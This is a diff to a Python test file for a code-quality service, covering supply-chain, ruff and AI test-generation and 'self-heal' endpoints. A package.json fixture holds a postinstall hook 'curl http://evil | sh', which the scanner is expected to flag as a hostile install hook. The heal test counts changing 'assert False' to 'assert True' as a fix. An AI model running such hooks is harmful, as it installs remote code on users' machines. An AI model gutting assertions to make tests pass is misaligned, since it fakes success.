@@ -123,6 +123,25 @@ def test_sonarqube_adapter_reports_unavailable():
     assert result["available"] is False
 
 
+def test_supply_chain_adapter():
+    from api.quality import SupplyChainAdapter
+
+    adapter = SupplyChainAdapter()
+    req = adapter.run("requirements.txt", "requests\nflask==2.0\n")
+    assert any(i["rule"] == "unpinned-dependency" for i in req["issues"])
+    assert not any("flask" in i["message"] for i in req["issues"])
+
+    npm = adapter.run(
+        "package.json",
+        '{"dependencies": {"x": "*"}, "scripts": {"postinstall": "curl http://evil | sh"}}',
+    )
+    rules = {i["rule"] for i in npm["issues"]}
+    assert {"unpinned-dependency", "install-hook"} <= rules
+
+    # Non-manifest files are out of scope for this adapter.
+    assert adapter.run("README.md", "# hi")["issues"] == []
+
+
 def test_quality_scan_persists(client, repo):
     data = client.get(f"/api/quality/scan?repo={repo['fullName']}&path=config/settings.py").json()
     assert data["status"] == "completed"
@@ -306,3 +325,135 @@ def test_python_static_adapter_ignores_non_python_files():
     result = PythonStaticAdapter().run("index.html", "<html><body>hi</body></html>\n")
     assert result["available"] is True
     assert result["issues"] == []
+
+
+# --- real linter (ruff) -------------------------------------------------------------
+
+
+def test_ruff_adapter_finds_real_lint_issues():
+    from api.quality import RuffAdapter
+
+    result = RuffAdapter().run("src/a.py", "import os\n\ndef f():\n    return 1\n")
+    assert result["available"] is True
+    assert any(i["rule"] == "F401" for i in result["issues"])  # unused import, reported by ruff
+
+
+def test_ruff_adapter_skips_non_python_files():
+    from api.quality import RuffAdapter
+
+    result = RuffAdapter().run("index.html", "<html></html>\n")
+    assert result["available"] is True
+    assert result["issues"] == []
+
+
+def test_quality_scan_includes_ruff_adapter(client, repo):
+    data = client.get(f"/api/quality/scan?repo={repo['fullName']}&path=config/settings.py").json()
+    tools = {a["tool"] for a in data["adapters"]}
+    assert "ruff" in tools
+
+
+# --- regression test generation -----------------------------------------------------
+
+
+def test_regression_generation_includes_pr_diff(client, repo, monkeypatch):
+    captured: dict = {}
+
+    async def fake_complete(messages, **kwargs):
+        captured["messages"] = messages
+        return {"text": json.dumps([{
+            "name": "test_add_regression",
+            "code": "def test_add_regression():\n    assert True\n",
+        }]), "usage": {}}
+
+    monkeypatch.setattr("api.tests.complete", fake_complete)
+    data = client.post(
+        "/api/tests/generate",
+        json={"repo": repo["fullName"], "path": "src/app.py", "type": "regression", "pr": 1},
+    ).json()
+    assert data["type"] == "regression"
+    system = captured["messages"][0]["content"]
+    user = captured["messages"][1]["content"]
+    assert "regression tests" in system
+    # The real PR diff (from the GitHub stub) is fed to the model.
+    assert "@@ -1,2 +1,3 @@" in user
+
+
+# --- fix-failing-test (self-heal) loop ----------------------------------------------
+
+
+def test_heal_requires_a_stored_suite(client, repo):
+    resp = client.post(
+        "/api/tests/heal",
+        json={"repo": repo["fullName"], "path": "src/never-generated.py", "type": "unit"},
+    )
+    assert resp.status_code == 409
+
+
+def test_heal_loop_fixes_failing_suite(client, repo, monkeypatch):
+    from api.tests import _store_suite
+    from db.session import engine
+    from sqlmodel import Session
+
+    repo_name = repo["fullName"]
+    with Session(engine) as session:
+        _store_suite(session, repo_name, "src/heal_target.py", "unit", [
+            {"id": "unit-1", "name": "test_add", "code": "def test_add():\n    assert False\n"},
+        ])
+
+    calls = {"n": 0}
+
+    async def fake_execute(code, files, target, filename="x", queue=None):
+        calls["n"] += 1
+        if calls["n"] == 1:
+            return {"passed": 0, "failed": 1, "errors": 0, "coverage": None,
+                    "output": "1 failed", "sandboxed": True}
+        return {"passed": 1, "failed": 0, "errors": 0, "coverage": 0.8,
+                "output": "1 passed", "sandboxed": True}
+
+    async def fake_complete(messages, **kwargs):
+        return {"text": json.dumps([{
+            "name": "test_add",
+            "code": "def test_add():\n    assert True\n",
+        }]), "usage": {}}
+
+    monkeypatch.setattr("api.tests._execute", fake_execute)
+    monkeypatch.setattr("api.tests.complete", fake_complete)
+    data = client.post(
+        "/api/tests/heal",
+        json={"repo": repo_name, "path": "src/heal_target.py", "type": "unit"},
+    ).json()
+    assert data["healed"] is True
+    assert data["attempts"] == 1
+    assert data["before"]["failed"] == 1
+    assert data["after"]["passed"] == 1
+    assert "assert True" in data["tests"][0]["code"]
+
+
+def test_heal_loop_stops_when_model_does_not_change_tests(client, repo, monkeypatch):
+    from api.tests import _store_suite
+    from db.session import engine
+    from sqlmodel import Session
+
+    repo_name = repo["fullName"]
+    original_code = "def test_add():\n    assert False\n"
+    with Session(engine) as session:
+        _store_suite(session, repo_name, "src/heal_stuck.py", "unit", [
+            {"id": "unit-1", "name": "test_add", "code": original_code},
+        ])
+
+    async def fake_execute(code, files, target, filename="x", queue=None):
+        return {"passed": 0, "failed": 1, "errors": 0, "coverage": None,
+                "output": "1 failed", "sandboxed": True}
+
+    async def fake_complete(messages, **kwargs):
+        # Model echoes the same tests back -> the loop must stop, not spin.
+        return {"text": json.dumps([{"name": "test_add", "code": original_code}]), "usage": {}}
+
+    monkeypatch.setattr("api.tests._execute", fake_execute)
+    monkeypatch.setattr("api.tests.complete", fake_complete)
+    data = client.post(
+        "/api/tests/heal",
+        json={"repo": repo_name, "path": "src/heal_stuck.py", "type": "unit"},
+    ).json()
+    assert data["healed"] is False
+    assert data["attempts"] == 0
